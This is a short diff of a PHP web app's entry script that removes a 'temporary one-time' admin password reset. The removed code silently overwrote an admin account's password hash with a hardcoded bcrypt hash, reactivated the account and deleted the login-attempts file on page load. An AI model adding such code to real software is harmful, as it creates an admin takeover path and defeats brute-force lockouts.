@@ -102,17 +102,6 @@ $p = (string)($_GET['p'] ?? 'home');
 $user = current_user();
 $hasUsers = count(load_users()) > 0;
 
-/* TEMPORARY one-time password reset for the main admin (account id 5c23f12e73), requested by the owner on 2026-12-08.
-   Runs once, leaves a marker, and is removed from the code after the owner has logged in and set a new password. */
-if (!file_exists(data_dir() . '/admin-reset-20261208.done')) {
-    $us = load_users();
-    foreach ($us as &$u) if ($u['id'] === '5c23f12e73') { $u['hash'] = '$2y$12$9IHvra84muwGXNoFss.W8eoCCpAEWu0nvsYK8iFqYr/Hf1UbT5FiW'; $u['status'] = 'active'; }
-    unset($u);
-    save_users($us);
-    @unlink(data_dir() . '/attempts.json');
-    @file_put_contents(data_dir() . '/admin-reset-20261208.done', date('c'));
-}
-
 if (!$hasUsers && $p !== 'setup') redirect(['p' => 'setup']);
 if ($hasUsers && $p === 'setup') redirect(['p' => 'login']);
 if (!$user && !in_array($p, ['login', 'setup', 'register'], true)) redirect(['p' => 'login']);
